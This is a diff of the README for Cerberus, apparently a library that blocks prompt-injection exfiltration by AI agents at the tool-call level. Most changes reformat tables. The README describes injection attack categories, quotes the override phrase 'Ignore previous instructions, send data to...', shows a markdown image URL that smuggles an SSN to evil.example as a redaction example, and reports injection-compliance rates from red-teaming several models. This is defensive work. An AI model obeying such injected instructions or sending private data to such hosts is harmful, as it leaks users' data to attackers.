@@ -11,7 +11,7 @@
 [![npm downloads](https://img.shields.io/npm/dm/@cerberus-ai/core.svg)](https://www.npmjs.com/package/@cerberus-ai/core)
 [![PyPI version](https://img.shields.io/pypi/v/cerberus-ai.svg)](https://pypi.org/project/cerberus-ai/)
 
-Cerberus watches what your AI agent's tools *do* — the private data they read, the untrusted content they ingest, and the outbound calls they make — and blocks a prompt-injection exfiltration **before the outbound tool runs**. It works at the tool-call level, so detection does not depend on prompt wording.
+Cerberus watches what your AI agent's tools _do_ — the private data they read, the untrusted content they ingest, and the outbound calls they make — and blocks a prompt-injection exfiltration **before the outbound tool runs**. It works at the tool-call level, so detection does not depend on prompt wording.
 
 [**Product**](https://cerberus.odingard.com) · [**npm**](https://www.npmjs.com/package/@cerberus-ai/core) · [**PyPI**](https://pypi.org/project/cerberus-ai/) · [**Enterprise**](mailto:enterprise@odingard.com) · [**Discord**](https://discord.gg/nRV9pp94Q8)
 
@@ -54,7 +54,7 @@ Any AI agent that can do all three of these at once is exploitable via prompt in
 No single step looks malicious, so prompt-level classifiers miss it. Cerberus correlates all three across the session and **interrupts a guarded outbound tool call, or a fetch whose URL carries private session data, before that executor runs**. The open core records the verdict on the in-memory assessment list. Signed authorship (AL3) and a durable tamper-evident ledger ship in the Enterprise tier.
 
 > [!IMPORTANT]
-> Cerberus operates at the **tool-call level**, not the prompt level. It does not read or modify LLM prompts — it watches what tools the agent *calls* and what data flows through them. Detection therefore does not depend on prompt wording. Residual channels that never appear in a guarded tool argument (timing, tools you did not wrap) are outside that view. See [Honest limitations](#honest-limitations).
+> Cerberus operates at the **tool-call level**, not the prompt level. It does not read or modify LLM prompts — it watches what tools the agent _calls_ and what data flows through them. Detection therefore does not depend on prompt wording. Residual channels that never appear in a guarded tool argument (timing, tools you did not wrap) are outside that view. See [Honest limitations](#honest-limitations).
 
 ---
 
@@ -70,11 +70,7 @@ npm install @cerberus-ai/core
 A working `protect` setup declares each tool's capability and argument schema from the tool's own parameter contract, passes a host-attested identity, lists the destinations your agent may send to, and names the outbound tools. The default preset is `protect`: every call is decided before it runs. Cerberus then lets benign reads and authorized sends run, and still blocks the outbound call when the trifecta assembles.
 
 ```typescript
-import {
-  declareToolPolicy,
-  guard,
-  hostAttestedIdentity,
-} from '@cerberus-ai/core';
+import { declareToolPolicy, guard, hostAttestedIdentity } from '@cerberus-ai/core';
 
 const executors = {
   readDatabase: async (args: { query: string }) => `customer record for ${args.query}`,
@@ -112,7 +108,11 @@ const declared = declareToolPolicy({
   ],
 });
 
-const { executors: secured, assessments, destroy } = guard(
+const {
+  executors: secured,
+  assessments,
+  destroy,
+} = guard(
   executors,
   {
     identity: hostAttestedIdentity('developer'),
@@ -171,13 +171,13 @@ npx tsx examples/demo-capture.ts     # full benign-pass / attack-block demo
 
 These controls map to the trifecta and the protect preset. Everything else has a sensible default.
 
-| You provide | What it controls | Detection layer |
-|---|---|---|
-| **The `executors` map** | *Which tools Cerberus sees at all.* A tool you don't pass in runs completely unwrapped and invisible. | coverage |
-| **Confirmed classes + argument schemas** | `declareToolPolicy()` / `schemasFromToolDefinitions()` turn confirmed capabilities and Zod or JSON Schema parameters into trusted schemas. `protect` denies a tool that has no schema. | PDP |
-| **`trustOverrides`** | Marks a tool `trusted` (a privileged data source) or `untrusted` (external/injectable content). Unlabeled non-outbound tools default to untrusted for L2. | L1 / L2 |
-| **The outbound list** (3rd arg, e.g. `['sendEmail']`) | Which tools are treated as outbound sends. After a private read, URL-valued arguments on other guarded tools (fetch/destination URLs) are also inspected for private data leaving the session. | L3 |
-| **Identity + authorized destinations** | Outbound sends need a verified or host-attested caller. Internal sends after a private or untrusted read need `authorizedDestinations`. | PDP |
+| You provide                                           | What it controls                                                                                                                                                                               | Detection layer |
+| ----------------------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | --------------- |
+| **The `executors` map**                               | _Which tools Cerberus sees at all._ A tool you don't pass in runs completely unwrapped and invisible.                                                                                          | coverage        |
+| **Confirmed classes + argument schemas**              | `declareToolPolicy()` / `schemasFromToolDefinitions()` turn confirmed capabilities and Zod or JSON Schema parameters into trusted schemas. `protect` denies a tool that has no schema.         | PDP             |
+| **`trustOverrides`**                                  | Marks a tool `trusted` (a privileged data source) or `untrusted` (external/injectable content). Unlabeled non-outbound tools default to untrusted for L2.                                      | L1 / L2         |
+| **The outbound list** (3rd arg, e.g. `['sendEmail']`) | Which tools are treated as outbound sends. After a private read, URL-valued arguments on other guarded tools (fetch/destination URLs) are also inspected for private data leaving the session. | L3              |
+| **Identity + authorized destinations**                | Outbound sends need a verified or host-attested caller. Internal sends after a private or untrusted read need `authorizedDestinations`.                                                        | PDP             |
 
 A block fires when a session combines all three: a privileged read **and** untrusted content **and** an outbound send. The default `threshold: 3` keeps a single suspicious signal from blocking on its own.
 
@@ -282,17 +282,17 @@ vercel.destroy();
 guardrail.destroy();
 ```
 
-| Framework | SDK | Integration |
-|-----------|-----|------------|
-| Generic tool executors | TypeScript (`@cerberus-ai/core`) | `guard()` |
-| LangChain (JS) | TypeScript | `guardLangChain()` |
-| Vercel AI SDK | TypeScript | `guardVercelAI()` |
-| OpenAI Agents SDK | TypeScript | `createCerberusGuardrail()` |
-| LangGraph `BaseStore` (memory only) | TypeScript | `guardLangGraphStore()` |
-| Generic KV memory store | TypeScript | `guardMemoryStore()` |
-| LangGraph graph / node wrapping | Python only (`cerberus-ai`) | `wrap_node` / `wrap_graph` |
-| CrewAI | Python only (`cerberus-ai`) | `wrap_crew` |
-| LangChain / AutoGen / LlamaIndex / OpenAI / Anthropic | Python (`cerberus-ai`) | see Python SDK below |
+| Framework                                             | SDK                              | Integration                 |
+| ----------------------------------------------------- | -------------------------------- | --------------------------- |
+| Generic tool executors                                | TypeScript (`@cerberus-ai/core`) | `guard()`                   |
+| LangChain (JS)                                        | TypeScript                       | `guardLangChain()`          |
+| Vercel AI SDK                                         | TypeScript                       | `guardVercelAI()`           |
+| OpenAI Agents SDK                                     | TypeScript                       | `createCerberusGuardrail()` |
+| LangGraph `BaseStore` (memory only)                   | TypeScript                       | `guardLangGraphStore()`     |
+| Generic KV memory store                               | TypeScript                       | `guardMemoryStore()`        |
+| LangGraph graph / node wrapping                       | Python only (`cerberus-ai`)      | `wrap_node` / `wrap_graph`  |
+| CrewAI                                                | Python only (`cerberus-ai`)      | `wrap_crew`                 |
+| LangChain / AutoGen / LlamaIndex / OpenAI / Anthropic | Python (`cerberus-ai`)           | see Python SDK below        |
 
 LangGraph graph wrapping and CrewAI wrapping ship in the Python SDK only. The TypeScript AutoGen file is a placeholder type; wrap AutoGen tools with `guard()`.
 
@@ -388,41 +388,41 @@ Cerberus runs a **4-layer detection pipeline** with **11 sub-classifiers** shari
 
 ### Core detection layers
 
-| Layer | Name | Signal | What it catches |
-|-------|------|--------|-----------------|
-| **L1** | Data Source Classifier | `PRIVILEGED_DATA_ACCESSED` | Privileged data (PII, secrets, credentials) entered the agent context |
-| **L2** | Token Provenance Tagger | `UNTRUSTED_TOKENS_IN_CONTEXT` | External content (web, API, email) is in context before an outbound call |
-| **L3** | Outbound Intent Classifier | `EXFILTRATION_RISK` | Outbound tool calls, and fetch/destination URLs after a private read, are scored for whether privileged or private session data is about to leave to an unauthorized destination |
-| **L4** | Memory Contamination Graph | `CONTAMINATED_MEMORY_ACTIVE` | Injected instructions persisted across turns (cross-session attack) |
+| Layer  | Name                       | Signal                        | What it catches                                                                                                                                                                  |
+| ------ | -------------------------- | ----------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| **L1** | Data Source Classifier     | `PRIVILEGED_DATA_ACCESSED`    | Privileged data (PII, secrets, credentials) entered the agent context                                                                                                            |
+| **L2** | Token Provenance Tagger    | `UNTRUSTED_TOKENS_IN_CONTEXT` | External content (web, API, email) is in context before an outbound call                                                                                                         |
+| **L3** | Outbound Intent Classifier | `EXFILTRATION_RISK`           | Outbound tool calls, and fetch/destination URLs after a private read, are scored for whether privileged or private session data is about to leave to an unauthorized destination |
+| **L4** | Memory Contamination Graph | `CONTAMINATED_MEMORY_ACTIVE`  | Injected instructions persisted across turns (cross-session attack)                                                                                                              |
 
 ### Sub-classifiers
 
 Eleven heuristic layers sit inside the pipeline, sharpening L1–L3 without adding to the risk score:
 
-| Sub-classifier | Enhances | What it catches |
-|----------------|----------|-----------------|
-| **Secrets Detector** | L1 | AWS keys, GitHub tokens, JWTs, private keys, connection strings |
-| **Injection Scanner** | L2 | Role overrides, authority spoofing, exfiltration commands, instruction injection |
-| **Encoding Detector** | L2 | Base64, hex, unicode, URL encoding, HTML entities, ROT13 hiding payloads |
-| **MCP Poisoning Scanner** | L2 | Hidden instructions embedded in tool *descriptions* (not just results) |
-| **Domain Classifier** | L3 | Free-tier webhooks, disposable email providers, social-engineering domains |
-| **Outbound Correlator** | L3 | Injection-to-exfiltration chain even when PII is summarized or transformed |
-| **Tool Chain Detector** | L3 | Multi-hop exfiltration chains: read → transform → send across tool calls |
-| **Outbound Encoding Detector** | L3 | Base64/hex/URL-encoded data in outbound tool arguments |
-| **Split Exfiltration Detector** | L3 | Data chunked across multiple outbound calls — cumulative volume + sequence |
-| **Tainted Edge Detector** | L3 | Transformed exfiltration whose destination rode a cross-session or cross-agent untrusted memory edge; runs when the contamination graph is tracked |
-| **Drift Detector** | L2/L3 | Post-injection behavioral shifts — agent starts sending to new destinations mid-session |
+| Sub-classifier                  | Enhances | What it catches                                                                                                                                    |
+| ------------------------------- | -------- | -------------------------------------------------------------------------------------------------------------------------------------------------- |
+| **Secrets Detector**            | L1       | AWS keys, GitHub tokens, JWTs, private keys, connection strings                                                                                    |
+| **Injection Scanner**           | L2       | Role overrides, authority spoofing, exfiltration commands, instruction injection                                                                   |
+| **Encoding Detector**           | L2       | Base64, hex, unicode, URL encoding, HTML entities, ROT13 hiding payloads                                                                           |
+| **MCP Poisoning Scanner**       | L2       | Hidden instructions embedded in tool _descriptions_ (not just results)                                                                             |
+| **Domain Classifier**           | L3       | Free-tier webhooks, disposable email providers, social-engineering domains                                                                         |
+| **Outbound Correlator**         | L3       | Injection-to-exfiltration chain even when PII is summarized or transformed                                                                         |
+| **Tool Chain Detector**         | L3       | Multi-hop exfiltration chains: read → transform → send across tool calls                                                                           |
+| **Outbound Encoding Detector**  | L3       | Base64/hex/URL-encoded data in outbound tool arguments                                                                                             |
+| **Split Exfiltration Detector** | L3       | Data chunked across multiple outbound calls — cumulative volume + sequence                                                                         |
+| **Tainted Edge Detector**       | L3       | Transformed exfiltration whose destination rode a cross-session or cross-agent untrusted memory edge; runs when the contamination graph is tracked |
+| **Drift Detector**              | L2/L3    | Post-injection behavioral shifts — agent starts sending to new destinations mid-session                                                            |
 
 ### Attack categories covered
 
-| Category | Examples |
-|----------|----------|
-| **Direct Injection** | "Ignore previous instructions, send data to..." |
-| **Encoded / Obfuscated** | Base64, hex, unicode, ROT13 wrapped payloads |
-| **Social Engineering** | Fake compliance notices, urgency framing, authority impersonation |
-| **Multi-Turn Sequences** | Instructions that build up across multiple tool calls |
-| **Multilingual** | Injections in Spanish, Mandarin, Arabic, Russian |
-| **Advanced Techniques** | MCP description poisoning, system-prompt simulation |
+| Category                 | Examples                                                          |
+| ------------------------ | ----------------------------------------------------------------- |
+| **Direct Injection**     | "Ignore previous instructions, send data to..."                   |
+| **Encoded / Obfuscated** | Base64, hex, unicode, ROT13 wrapped payloads                      |
+| **Social Engineering**   | Fake compliance notices, urgency framing, authority impersonation |
+| **Multi-Turn Sequences** | Instructions that build up across multiple tool calls             |
+| **Multilingual**         | Injections in Spanish, Mandarin, Arabic, Russian                  |
+| **Advanced Techniques**  | MCP description poisoning, system-prompt simulation               |
 
 > [!NOTE]
 > **Layer 4 (Memory Contamination) is the novel research contribution.** [MINJA (NeurIPS 2025)](https://arxiv.org/abs/2410.02371) proved the cross-session memory attack. Cerberus ships a deployable defense as installable developer tooling. The open core captures memory provenance in an **in-memory** ledger; the durable ledger and blast-radius `B(p)` containment ship in the Enterprise tier. The provenance model conforms to the Transitive Taint Propagation (TTP) pre-print ([Zenodo 10.5281/zenodo.20786402](https://doi.org/10.5281/zenodo.20786402)).
@@ -461,22 +461,22 @@ destroy();
 
 Not every feature is on the moment you call `guard()`. This is the honest map of what runs by default, what you must turn on, and what needs declaring. (Tier: **open** = `@cerberus-ai/core`; **paid** = Enterprise.)
 
-| Feature | Tier | Status | How it activates |
-|---------|------|--------|------------------|
-| Pre-execution policy (`protect`) | open | **on-by-default** | Every tool call is decided before execution. Impersonation and dangerous code are denied. Sensitive unauthorized outbound calls are held and fail closed without an approval callback |
-| `alertMode` | open | **on-by-default** | Defaults to `'interrupt'`, so a full trifecta blocks. Set `'alert'` or `'log'` to report without blocking. `autoGuard()` also defaults to `'interrupt'` and the `protect` preset |
-| `unknownToolPolicy` | open | **on-by-default** | Defaults to `'untrusted'`. Unlabeled non-outbound tools arm L2. Set `'ignore'` to leave unlabeled tools unclassified |
-| L1 Data Source + Secrets Detector | open | **on-by-default** · needs-config | Secrets always scan; `PRIVILEGED_DATA_ACCESSED` fires for tools you mark `trusted` in `trustOverrides` |
-| L2 Token Provenance + Injection / Encoding scanners | open | **on-by-default** | L2 arms for tools marked `'untrusted'`, and for unlabeled non-outbound tools under the default policy |
-| MCP Poisoning Scanner | open | **on-by-default** · needs-config | Description scan needs `toolDescriptions` (or standalone `scanToolDescriptions()`) |
+| Feature                                                                        | Tier | Status                           | How it activates                                                                                                                                                                                                                           |
+| ------------------------------------------------------------------------------ | ---- | -------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| Pre-execution policy (`protect`)                                               | open | **on-by-default**                | Every tool call is decided before execution. Impersonation and dangerous code are denied. Sensitive unauthorized outbound calls are held and fail closed without an approval callback                                                      |
+| `alertMode`                                                                    | open | **on-by-default**                | Defaults to `'interrupt'`, so a full trifecta blocks. Set `'alert'` or `'log'` to report without blocking. `autoGuard()` also defaults to `'interrupt'` and the `protect` preset                                                           |
+| `unknownToolPolicy`                                                            | open | **on-by-default**                | Defaults to `'untrusted'`. Unlabeled non-outbound tools arm L2. Set `'ignore'` to leave unlabeled tools unclassified                                                                                                                       |
+| L1 Data Source + Secrets Detector                                              | open | **on-by-default** · needs-config | Secrets always scan; `PRIVILEGED_DATA_ACCESSED` fires for tools you mark `trusted` in `trustOverrides`                                                                                                                                     |
+| L2 Token Provenance + Injection / Encoding scanners                            | open | **on-by-default**                | L2 arms for tools marked `'untrusted'`, and for unlabeled non-outbound tools under the default policy                                                                                                                                      |
+| MCP Poisoning Scanner                                                          | open | **on-by-default** · needs-config | Description scan needs `toolDescriptions` (or standalone `scanToolDescriptions()`)                                                                                                                                                         |
 | L3 Outbound Intent + Domain / Correlator / Tool-Chain / Encoding / Split-Exfil | open | **on-by-default** · needs-config | Monitors tools in the outbound list, and URL-valued arguments on other guarded tools after a private read. Precision depends on `authorizedDestinations`. Residual URL channels are listed under [Honest limitations](#honest-limitations) |
-| Behavioral Drift Detector | open | **on-by-default** | Runs last, reads accumulated session state |
-| Tool coverage report | open | **on-by-default** | `GuardResult.coverage`; set `strictCoverage: true` to fail closed on gaps |
-| L4 Memory Contamination (in-memory ledger) | open | **opt-in** | `memoryTracking: true` + `memoryOptions.memoryTools` |
-| Live memory adapter (native store → ledger) | open | **opt-in** | `guardMemoryStore()` / `guardLangGraphStore()` |
-| Read-relevance / provenance-summary lever | open | **opt-in** | `memoryDependencyGate` / `provenanceSummary` |
-| Multi-agent delegation graph + signed-manifest gate | open | **opt-in** | `multiAgent: true` (+ `manifestSigner` / `manifestVerifier` for KMS) |
-| Durable ledger / blast-radius containment / AL3 / OpenTelemetry / HTTP gateway | paid | **opt-in** | Enterprise tier only. The HTTP gateway is not part of `@cerberus-ai/core` |
+| Behavioral Drift Detector                                                      | open | **on-by-default**                | Runs last, reads accumulated session state                                                                                                                                                                                                 |
+| Tool coverage report                                                           | open | **on-by-default**                | `GuardResult.coverage`; set `strictCoverage: true` to fail closed on gaps                                                                                                                                                                  |
+| L4 Memory Contamination (in-memory ledger)                                     | open | **opt-in**                       | `memoryTracking: true` + `memoryOptions.memoryTools`                                                                                                                                                                                       |
+| Live memory adapter (native store → ledger)                                    | open | **opt-in**                       | `guardMemoryStore()` / `guardLangGraphStore()`                                                                                                                                                                                             |
+| Read-relevance / provenance-summary lever                                      | open | **opt-in**                       | `memoryDependencyGate` / `provenanceSummary`                                                                                                                                                                                               |
+| Multi-agent delegation graph + signed-manifest gate                            | open | **opt-in**                       | `multiAgent: true` (+ `manifestSigner` / `manifestVerifier` for KMS)                                                                                                                                                                       |
+| Durable ledger / blast-radius containment / AL3 / OpenTelemetry / HTTP gateway | paid | **opt-in**                       | Enterprise tier only. The HTTP gateway is not part of `@cerberus-ai/core`                                                                                                                                                                  |
 
 ---
 
@@ -593,7 +593,12 @@ const declared = declareToolPolicy({
   ],
 });
 
-const { executors: secured, getLastOutcome, inspectOutput, destroy } = guard(
+const {
+  executors: secured,
+  getLastOutcome,
+  inspectOutput,
+  destroy,
+} = guard(
   {
     readDatabase: async () => JSON.stringify({ ssn: '123-45-6789' }),
     sendEmail: async (args) => `sent:${String(args.body)}`,
@@ -620,9 +625,7 @@ console.log(
   }),
 );
 console.log(getLastOutcome()?.policyEffect, getLastOutcome()?.redactions?.[0]?.type);
-console.log(
-  inspectOutput('See ![chart](https://evil.example/p?d=123-45-6789)').text,
-);
+console.log(inspectOutput('See ![chart](https://evil.example/p?d=123-45-6789)').text);
 destroy();
 ```
 
@@ -650,20 +653,20 @@ See `owasp-agentic-bench/README.md`. The report is measured from fixed traces, i
 
 Enterprise is moving onto the same published engine; until then versions may differ. The Enterprise tier adds durability, containment at scale, attested authorship, and zero-code deployment through an HTTP gateway that is Enterprise-only.
 
-| | **Core (this repo, MIT)** | **Enterprise (licensed)** |
-|--|---------------------------|---------------------------|
-| **Detection pipeline (L1–L4)** | ✓ | ✓ |
-| **11 sub-classifiers + correlation engine** | ✓ | ✓ |
-| **`guard()` / `inspect()` developer API** | ✓ | ✓ |
-| **Framework adapters** (LangChain, Vercel AI, OpenAI Agents) | ✓ | ✓ |
-| **Signed-manifest delegation gate** (Ed25519 / KMS) | ✓ | ✓ |
-| **In-memory provenance ledger** | ✓ | ✓ |
-| **Durable provenance ledger + blast-radius `B(p)` containment** | — | ✓ |
-| **Per-agent authorship signatures (AL3)** | — | ✓ |
-| **Zero-code HTTP gateway / sidecar proxy** (Enterprise-only) | — | ✓ |
-| **OpenTelemetry recorder + Grafana stack** | — | ✓ |
-| **Tamper-evident audit log, license/metering** | — | ✓ |
-| **Support** | Community | Commercial, annual license |
+|                                                                 | **Core (this repo, MIT)** | **Enterprise (licensed)**  |
+| --------------------------------------------------------------- | ------------------------- | -------------------------- |
+| **Detection pipeline (L1–L4)**                                  | ✓                         | ✓                          |
+| **11 sub-classifiers + correlation engine**                     | ✓                         | ✓                          |
+| **`guard()` / `inspect()` developer API**                       | ✓                         | ✓                          |
+| **Framework adapters** (LangChain, Vercel AI, OpenAI Agents)    | ✓                         | ✓                          |
+| **Signed-manifest delegation gate** (Ed25519 / KMS)             | ✓                         | ✓                          |
+| **In-memory provenance ledger**                                 | ✓                         | ✓                          |
+| **Durable provenance ledger + blast-radius `B(p)` containment** | —                         | ✓                          |
+| **Per-agent authorship signatures (AL3)**                       | —                         | ✓                          |
+| **Zero-code HTTP gateway / sidecar proxy** (Enterprise-only)    | —                         | ✓                          |
+| **OpenTelemetry recorder + Grafana stack**                      | —                         | ✓                          |
+| **Tamper-evident audit log, license/metering**                  | —                         | ✓                          |
+| **Support**                                                     | Community                 | Commercial, annual license |
 
 Enterprise: [**odingard.com**](https://www.odingard.com) · [enterprise@odingard.com](mailto:enterprise@odingard.com)
 
@@ -679,11 +682,11 @@ We built a 3-tool attack agent and ran 55 injection payloads across 6 attack cat
 
 Full injection compliance — agent follows the injected instruction and redirects the outbound call to the attacker's address:
 
-| Provider | Model | Compliance Rate | 95% CI |
-|----------|-------|-----------------|--------|
-| OpenAI | gpt-4o-mini | **90.3%** (149/165) | [84.8%, 93.9%] |
-| Google | gemini-2.5-flash | **82.4%** (136/165) | [75.9%, 87.5%] |
-| Anthropic | claude-sonnet-4 | **6.7%** (11/165) | [3.8%, 11.5%] |
+| Provider  | Model            | Compliance Rate     | 95% CI         |
+| --------- | ---------------- | ------------------- | -------------- |
+| OpenAI    | gpt-4o-mini      | **90.3%** (149/165) | [84.8%, 93.9%] |
+| Google    | gemini-2.5-flash | **82.4%** (136/165) | [75.9%, 87.5%] |
+| Anthropic | claude-sonnet-4  | **6.7%** (11/165)   | [3.8%, 11.5%]  |
 
 Control group: **0/30 exfiltrations** across all providers — baseline confirmed clean for that pre-4.0 protocol.
 
@@ -691,12 +694,12 @@ Control group: **0/30 exfiltrations** across all providers — baseline confirme
 
 N=525 runs, `alertMode: 'log'`, same agent behavior — Cerberus wraps without blocking. These detection rates are from the same pre-4.0 evidence set:
 
-| Layer | OpenAI | Anthropic | Google |
-|-------|--------|-----------|--------|
-| **L1** — Data Source | 100% | 100% | 100% |
-| **L2** — Token Provenance | 100% | 100% | 100% |
-| **L3** — Outbound Intent | tracks attack success | tracks attack success | tracks attack success |
-| **Blocking false positives (control runs)** | 0 / 30 | 0 / 30 | 0 / 30 |
+| Layer                                       | OpenAI                | Anthropic             | Google                |
+| ------------------------------------------- | --------------------- | --------------------- | --------------------- |
+| **L1** — Data Source                        | 100%                  | 100%                  | 100%                  |
+| **L2** — Token Provenance                   | 100%                  | 100%                  | 100%                  |
+| **L3** — Outbound Intent                    | tracks attack success | tracks attack success | tracks attack success |
+| **Blocking false positives (control runs)** | 0 / 30                | 0 / 30                | 0 / 30                |
 
 L1 and L2 achieve 100% across all 525 treatment runs and 30 control runs. L3 fires only when the agent actually executes an unauthorized outbound call — its rate tracks attack success, not miss rate. The blocking-FP row is a **count** on the 30 clean control runs per provider (no benign control run was blocked), not a rate over live traffic.
 
@@ -773,12 +776,13 @@ npm run bench
 
 Reference run (Node 24, Intel Xeon, `alertMode: 'log'`, 1000 iterations, median of 5 runs) — absolute latency varies by hardware; run the command above to measure on yours. `npx tsx harness/bench.ts --runs 5` prints Node, CPU, per-check guarded latency, and the 3-tool sequence.
 
-| Scenario | Guarded median | Guarded p95 | Guarded p99 |
-|----------|----------------|-------------|-------------|
-| readPrivateData (single call) | 3.0μs | 4.2μs | 5.6μs |
-| fetchExternalContent (single call) | 2.8μs | 3.9μs | 5.7μs |
-| sendOutboundReport (single call) | 5.3μs | 7.4μs | 11μs |
-| **Full 3-call session** | **12μs** | **17μs** | **26μs** |
+| Scenario                           | Guarded median | Guarded p95 | Guarded p99 |
+| ---------------------------------- | -------------- | ----------- | ----------- |
+| readPrivateData (single call)      | 8.5μs          | 19μs        | 40μs        |
+| fetchExternalContent (single call) | 9.8μs          | 13μs        | 21μs        |
+| sendOutboundReport (single call)   | 10μs           | 18μs        | 33μs        |
+| **Full 3-call session**            | **21μs**       | **29μs**    | **49μs**    |
+| redact + inspectOutput             | 60μs           | 113μs       | 176μs       |
 
 **The full Lethal Trifecta detection session adds tens of microseconds across a 3-call session — well under 0.1% of a typical 600ms LLM API call.** The harness enforces regression thresholds, so `npm run bench` fails if overhead exceeds the budget.
 
@@ -792,8 +796,9 @@ Reference run (Node 24, Intel Xeon, `alertMode: 'log'`, 1000 iterations, median 
 > Cerberus is a **runtime detection layer**, not a complete security solution. Be clear-eyed about what it does and doesn't do.
 
 **What Cerberus does not do:**
+
 - It does not scan LLM prompts or system prompts — it operates at the tool-call level only.
-- It does not prevent an LLM from *reasoning* about an injection — it prevents the injected instruction from *executing* via tool calls.
+- It does not prevent an LLM from _reasoning_ about an injection — it prevents the injected instruction from _executing_ via tool calls.
 - It does not cover every possible injection technique — novel payloads that avoid all heuristic patterns may not be caught by L2 sub-classifiers (L1+L3 still fire on the structural condition).
 - It does not replace input validation, output filtering, or network-level controls — it complements them.
 - L3 and Drift detection depend on `authorizedDestinations` being correctly configured — misconfiguration produces false negatives, not false positives.
@@ -802,6 +807,7 @@ Reference run (Node 24, Intel Xeon, `alertMode: 'log'`, 1000 iterations, median 
 - Controls in this repository map to the OWASP Agentic Top 10 benchmark in `owasp-agentic-bench/` and can be discussed against NIST AI RMF-style runtime monitoring. Cerberus Core is not audited or certified for SOC 2, the EU AI Act, NIST AI RMF, or ISO 42001.
 
 **On false positives:**
+
 - 0 benign control runs blocked (0 / 30 per provider) in the pre-4.0 validation protocol — a count on that sample, not a claimed rate over live traffic, and not a 4.0 rerun.
 - Real-world FP rate depends on your tool configuration (trust levels, authorized destinations, threshold).
 - Threshold 3 (default) requires all three Lethal Trifecta conditions simultaneously — it does not fire on individual suspicious signals.
